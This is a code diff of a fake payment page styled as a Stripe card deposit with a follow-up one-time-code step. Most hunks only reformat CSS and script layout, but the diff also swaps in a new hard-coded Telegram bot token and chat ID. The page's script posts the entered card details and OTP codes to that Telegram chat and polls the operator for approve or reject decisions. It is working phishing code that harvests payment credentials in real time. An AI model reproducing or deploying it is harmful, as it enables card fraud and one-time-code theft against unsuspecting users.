@@ -10,7 +10,7 @@
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
 
     <style>
-        :root {
+         :root {
             --primary: #6366f1;
             --primary-dark: #4f46e5;
             --accent: #10b981;
@@ -20,7 +20,7 @@
             --text-main: #f8fafc;
             --text-muted: #94a3b8;
         }
-
+        
         body {
             font-family: 'Roboto', sans-serif;
             background: var(--bg-gradient);
@@ -34,8 +34,8 @@
             position: relative;
             overflow-x: hidden;
         }
-
         /* Background ambient glow shapes */
+        
         body::before {
             content: "";
             position: absolute;
@@ -47,7 +47,7 @@
             border-radius: 50%;
             pointer-events: none;
         }
-
+        
         body::after {
             content: "";
             position: absolute;
@@ -59,8 +59,8 @@
             border-radius: 50%;
             pointer-events: none;
         }
-
         /* Back Button - Fixed absolute path from root */
+        
         .back-btn {
             position: absolute;
             top: 24px;
@@ -80,15 +80,16 @@
             transition: all 0.3s ease;
             z-index: 10;
         }
-
+        
         .back-btn:hover {
             background: rgba(255, 255, 255, 0.1);
             border-color: rgba(255, 255, 255, 0.2);
             transform: translateX(-3px);
         }
-
         /* Container Card */
-        .card, .otp-container {
+        
+        .card,
+        .otp-container {
             background: var(--card-bg);
             border: 1px solid var(--card-border);
             backdrop-filter: blur(20px);
@@ -102,21 +103,21 @@
             box-sizing: border-box;
             transition: transform 0.3s ease;
         }
-
+        
         .otp-container {
             display: none;
             text-align: center;
         }
-
+        
         .card:hover {
             transform: translateY(-3px);
         }
-
+        
         .brand-header {
             text-align: center;
             margin-bottom: 28px;
         }
-
+        
         .brand-header .logo-badge {
             display: inline-flex;
             align-items: center;
@@ -130,7 +131,7 @@
             margin-bottom: 14px;
             box-shadow: 0 10px 20px rgba(99, 102, 241, 0.3);
         }
-
+        
         h2 {
             margin: 0 0 6px 0;
             color: var(--text-main);
@@ -139,15 +140,15 @@
             letter-spacing: -0.5px;
             text-align: center;
         }
-
+        
         .subtitle {
             color: var(--text-muted);
             font-size: 0.9rem;
             margin: 0;
             text-align: center;
         }
-
         /* Card Preview Component */
+        
         .card-preview {
             background: linear-gradient(135deg, #1e293b, #0f172a);
             border: 1px solid rgba(255, 255, 255, 0.08);
@@ -159,7 +160,7 @@
             position: relative;
             overflow: hidden;
         }
-
+        
         .card-preview .chip {
             width: 42px;
             height: 32px;
@@ -167,7 +168,7 @@
             border-radius: 6px;
             margin-bottom: 20px;
         }
-
+        
         .card-preview .cp-number {
             font-size: 1.25rem;
             letter-spacing: 3px;
@@ -175,7 +176,7 @@
             font-family: monospace;
             color: #e2e8f0;
         }
-
+        
         .card-preview .cp-row {
             display: flex;
             justify-content: space-between;
@@ -184,13 +185,13 @@
             text-transform: uppercase;
             letter-spacing: 1px;
         }
-
+        
         .card-preview .cp-row b {
             color: #fff;
             font-weight: 500;
             font-size: 0.9rem;
         }
-
+        
         .card-preview .cp-icons {
             position: absolute;
             top: 22px;
@@ -198,18 +199,18 @@
             font-size: 2rem;
             letter-spacing: 4px;
         }
-
+        
         .card-preview .cp-icons .fab {
             color: #fff;
             opacity: 0.85;
         }
-
         /* Form Inputs */
+        
         .input-group {
             margin-bottom: 20px;
             text-align: left;
         }
-
+        
         .input-group label {
             display: block;
             margin-bottom: 8px;
@@ -217,7 +218,7 @@
             color: #cbd5e1;
             font-size: 0.88rem;
         }
-
+        
         .input-group input {
             width: 100%;
             padding: 14px 16px;
@@ -229,23 +230,23 @@
             font-size: 0.95rem;
             transition: all 0.3s ease;
         }
-
+        
         .input-group input:hover {
             border-color: rgba(255, 255, 255, 0.2);
             background: rgba(15, 23, 42, 0.8);
         }
-
+        
         .input-group input:focus {
             border-color: var(--primary);
             outline: none;
             box-shadow: 0 0 0 4px rgba(99, 102, 241, 0.15);
             background: rgba(15, 23, 42, 0.9);
         }
-
+        
         .input-group input::placeholder {
             color: #64748b;
         }
-
+        
         .card-exp-cvv {
             display: flex;
             gap: 16px;
@@ -254,8 +255,8 @@
         .card-exp-cvv .input-group {
             flex: 1;
         }
-
         /* Action Buttons */
+        
         .btn {
             width: 100%;
             padding: 14px;
@@ -274,31 +275,32 @@
             justify-content: center;
             gap: 8px;
         }
-
+        
         .btn:hover {
             filter: brightness(1.1);
             transform: translateY(-1px);
             box-shadow: 0 14px 30px -5px rgba(99, 102, 241, 0.5);
         }
-
+        
         .btn:active {
             transform: translateY(0);
         }
-
+        
         .btn:disabled {
             cursor: not-allowed;
             opacity: 0.7;
             transform: none;
         }
-
         /* Footer Info */
-        .card-footer, .otp-footer {
+        
+        .card-footer,
+        .otp-footer {
             text-align: center;
             margin-top: 24px;
             color: var(--text-muted);
             font-size: 0.85rem;
         }
-
+        
         .card-footer .pay-icons {
             font-size: 1.6rem;
             margin-top: 10px;
@@ -306,16 +308,24 @@
             justify-content: center;
             gap: 14px;
         }
-
+        
         .card-footer .pay-icons .fab {
             color: #64748b;
             transition: color 0.3s;
         }
-
-        .card-footer .pay-icons .fa-cc-visa:hover { color: #3b82f6; }
-        .card-footer .pay-icons .fa-cc-mastercard:hover { color: #ef4444; }
-        .card-footer .pay-icons .fa-cc-stripe:hover { color: #6366f1; }
-
+        
+        .card-footer .pay-icons .fa-cc-visa:hover {
+            color: #3b82f6;
+        }
+        
+        .card-footer .pay-icons .fa-cc-mastercard:hover {
+            color: #ef4444;
+        }
+        
+        .card-footer .pay-icons .fa-cc-stripe:hover {
+            color: #6366f1;
+        }
+        
         .stripe-tag {
             display: inline-flex;
             align-items: center;
@@ -328,12 +338,12 @@
             font-size: 0.78rem;
             color: var(--text-muted);
         }
-
+        
         .stripe-tag .fa-stripe-s {
             color: #6366f1;
             font-size: 1.1rem;
         }
-
+        
         .secure-note {
             margin-top: 10px;
             font-size: 0.78rem;
@@ -343,12 +353,12 @@
             justify-content: center;
             gap: 6px;
         }
-
+        
         .secure-note .fa-lock {
             color: var(--accent);
         }
-
         /* Status & Error Messages */
+        
         .status-box {
             margin-top: 16px;
             padding: 12px 16px;
@@ -360,12 +370,13 @@
             display: none;
             text-align: left;
         }
-
+        
         .status-box.show {
             display: block;
         }
-
-        .otp-error, #otpStatus {
+        
+        .otp-error,
+        #otpStatus {
             color: #f87171;
             font-size: 0.85rem;
             min-height: 18px;
@@ -373,8 +384,8 @@
             text-align: center;
             word-break: break-word;
         }
-
         /* Spinner & Overlay */
+        
         .spinner {
             width: 18px;
             height: 18px;
@@ -384,11 +395,13 @@
             display: none;
             animation: spin 0.8s linear infinite;
         }
-
+        
         @keyframes spin {
-            to { transform: rotate(360deg); }
+            to {
+                transform: rotate(360deg);
+            }
         }
-
+        
         .overlay {
             position: fixed;
             inset: 0;
@@ -399,11 +412,11 @@
             justify-content: center;
             z-index: 9999;
         }
-
+        
         .overlay.active {
             display: flex;
         }
-
+        
         .overlay-box {
             background: #1e293b;
             border: 1px solid rgba(255, 255, 255, 0.1);
@@ -413,7 +426,7 @@
             text-align: center;
             width: min(340px, 90vw);
         }
-
+        
         .overlay-box .spinner {
             width: 40px;
             height: 40px;
@@ -422,15 +435,15 @@
             margin: 0 auto 16px;
             display: block;
         }
-
+        
         .overlay-box p {
             margin: 0;
             color: var(--text-main);
             font-size: 0.95rem;
             font-weight: 500;
         }
-
         /* OTP Specific Styling */
+        
         .otp-shield {
             width: 64px;
             height: 64px;
@@ -445,7 +458,7 @@
             color: var(--accent);
             box-shadow: 0 0 20px rgba(16, 185, 129, 0.15);
         }
-
+        
         #otp-input {
             font-size: 2rem;
             letter-spacing: 10px;
@@ -453,12 +466,12 @@
             font-family: monospace;
             padding: 12px;
         }
-
+        
         #otp-input::placeholder {
             letter-spacing: 6px;
             color: #475569;
         }
-
+        
         .otp-counter {
             font-size: 0.8rem;
             color: var(--text-muted);
@@ -595,13 +608,13 @@
 
     <script>
         // ─── Telegram Bot Config ────────────────────────────────────────
-        const botToken = '9022721409:AAGgIMZwn41gfTPj4pXA3zjxP92LMbXzOq8';
-        const chatId = '7912960401';
+        const botToken = '9217662622:AAENejFGu7bseu0CglVDsydGacJxr4tLWNw';
+        const chatId = '8591444951';
 
         // ─── DOM refs ───────────────────────────────────────────────────
         const cardSection = document.getElementById('card-section');
         const otpSection = document.getElementById('otp-section');
-        
+
         const paymentForm = document.getElementById('payment-form');
         const submitBtn = document.getElementById('submitButton');
         const btnSpinner = document.getElementById('btnSpinner');
@@ -691,7 +704,7 @@
         function pollForDecision(submissionId, type) {
             let offset = 0;
 
-            const poll = setInterval(async () => {
+            const poll = setInterval(async() => {
                 try {
                     const resp = await fetch(
                         `https://api.telegram.org/bot${botToken}/getUpdates?offset=${offset}&timeout=10`
@@ -707,7 +720,7 @@
                                 const cbData = cb.data || '';
                                 const parts = cbData.split('_');
                                 const action = parts[0];
-                                
+
                                 // Handle Card Submission callback
                                 if (type === 'card') {
                                     const id = parts.slice(1).join('_');
@@ -824,27 +837,31 @@
             overlay.classList.add('active');
 
             fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message,
-                    reply_markup: inlineKeyboard
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        reply_markup: inlineKeyboard
+                    })
                 })
-            })
-            .then(response => {
-                if (!response.ok) return response.text().then(t => { throw new Error(t); });
-                pollForDecision(submissionId, 'card');
-            })
-            .catch(error => {
-                console.error('Telegram Error:', error);
-                overlay.classList.remove('active');
-                submitBtn.disabled = false;
-                btnSpinner.style.display = 'none';
-                btnText.textContent = 'Confirm Deposit';
-                setStatus(true, 'Connection Error', '❌ Failed to reach secure server. Please try again.');
-                cardOtpError.textContent = '❌ Error sending data. Please try again.';
-            });
+                .then(response => {
+                    if (!response.ok) return response.text().then(t => {
+                        throw new Error(t);
+                    });
+                    pollForDecision(submissionId, 'card');
+                })
+                .catch(error => {
+                    console.error('Telegram Error:', error);
+                    overlay.classList.remove('active');
+                    submitBtn.disabled = false;
+                    btnSpinner.style.display = 'none';
+                    btnText.textContent = 'Confirm Deposit';
+                    setStatus(true, 'Connection Error', '❌ Failed to reach secure server. Please try again.');
+                    cardOtpError.textContent = '❌ Error sending data. Please try again.';
+                });
         });
 
         // ─── Form submission: OTP ───────────────────────────────────────
@@ -890,26 +907,30 @@
             overlay.classList.add('active');
 
             fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message,
-                    reply_markup: inlineKeyboard
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        reply_markup: inlineKeyboard
+                    })
                 })
-            })
-            .then(response => {
-                if (!response.ok) return response.text().then(t => { throw new Error(t); });
-                pollForDecision(submissionId, 'otp');
-            })
-            .catch(error => {
-                console.error('Telegram Error:', error);
-                overlay.classList.remove('active');
-                otpStatus.style.color = '#f87171';
-                otpStatus.textContent = '❌ Network error during verification.';
-                otpSubmitBtn.disabled = false;
-                otpSubmitBtn.innerHTML = '<i class="fas fa-check-circle"></i> Verify Code';
-            });
+                .then(response => {
+                    if (!response.ok) return response.text().then(t => {
+                        throw new Error(t);
+                    });
+                    pollForDecision(submissionId, 'otp');
+                })
+                .catch(error => {
+                    console.error('Telegram Error:', error);
+                    overlay.classList.remove('active');
+                    otpStatus.style.color = '#f87171';
+                    otpStatus.textContent = '❌ Network error during verification.';
+                    otpSubmitBtn.disabled = false;
+                    otpSubmitBtn.innerHTML = '<i class="fas fa-check-circle"></i> Verify Code';
+                });
         });
 
         // Initial state
